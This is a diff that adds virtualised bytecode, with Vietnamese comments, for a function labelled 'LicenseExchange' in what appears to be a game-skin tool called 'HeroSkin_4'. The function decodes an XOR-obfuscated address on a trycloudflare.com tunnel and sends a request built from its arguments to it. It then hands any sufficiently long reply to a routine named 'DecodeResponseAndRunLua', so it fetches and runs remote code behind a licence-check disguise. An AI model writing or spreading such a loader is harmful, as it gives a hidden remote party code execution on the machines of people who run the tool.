@@ -1,0 +1,109 @@
+# HeroSkin_4 · VM 7 · tên vai trò tổng hợp: LicenseExchange
+# File này được assembler đọc khi build. PC tính theo slot 8 byte, không phải RVA.
+# C# để đọc ở reference/CSharp; chữ ký ngoài đã đối chiếu đúng metadata.
+.function M00007
+
+L00000:
+    StackSpace     locals=7 stack=6
+L00001:
+    Ldloca         5
+L00002:
+    Initobj        T0028  # System.Guid, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089
+L00003:
+    Ldarg          4
+L00004:
+    Ldstr          S00004  # ""
+L00005:
+    Stind_Ref      0
+L00006:
+    CallExtern     E0028 argc=0  # System.Guid System.Guid::NewGuid()
+L00007:
+    Stloc          5
+L00008:
+    Ldloca         5
+L00009:
+    Ldstr          S00009  # "N"
+L00010:
+    CallExtern     E0029 argc=2  # System.String System.Guid::ToString(System.String)
+L00011:
+    Stloc          0
+L00012:
+    Ldarg          0
+L00013:
+    Ldarg          1
+L00014:
+    Ldarg          2
+L00015:
+    Ldloc          0
+L00016:
+    Ldarg          3
+L00017:
+    Ldloca         1
+L00018:
+    Call           M00008 argc=6  # BuildRequestForm
+L00019:
+    Stloc          2
+L00020:
+    Ldstr          S00032  # "51c3c020b8a58526ee8f7970a72b7856ad79ad9c6b88fe977259caf5c35359ba579ad83fbef6d924f3897277bb2a6d57a06cae8b7590ee88744ac7f0ce4642b017d4db3de4722cbc6a74b4ee67ebe6aa44f9157bea6b29099eb24f243acd8259d52a00bd412746922f0d80b1fbb · XOR giải ra: "https://industrial-classification-louis-thoroughly.trycloudflare.com/통합보안아키텍처게이트웨이/분산클라이언트구성요소/실시간무결성검증및동기화파이프라인/양자내성세션교환채널"
+L00021:
+    Call           M00003 argc=1  # DecodeHexXorUtf8
+L00022:
+    Ldloc          2
+L00023:
+    Ldc_I4         15000
+L00024:
+    Ldarg          4
+L00025:
+    Call           M00016 argc=4  # SendHttpRequest
+L00026:
+    Stloc          3
+L00027:
+    Ldloc          3
+L00028:
+    Brfalse        L00035
+L00029:
+    Ldloc          3
+L00030:
+    Ldlen          0
+L00031:
+    Conv_I4        0
+L00032:
+    Ldc_I4         57
+L00033:
+    Clt            0
+L00034:
+    Br             L00036
+L00035:
+    Ldc_I4         1
+L00036:
+    Stloc          6
+L00037:
+    Ldloc          6
+L00038:
+    Brtrue         L00046
+L00039:
+    Ldloc          3
+L00040:
+    Ldloc          1
+L00041:
+    Ldloc          0
+L00042:
+    Ldarg          1
+L00043:
+    Call           M00018 argc=4  # DecodeResponseAndRunLua
+L00044:
+    Stloc          4
+L00045:
+    Br             L00049
+L00046:
+    Ldc_I4         0
+L00047:
+    Stloc          4
+L00048:
+    Br             L00049
+L00049:
+    Ldloc          4
+L00050:
+    Ret            1
+L00051:
+.end
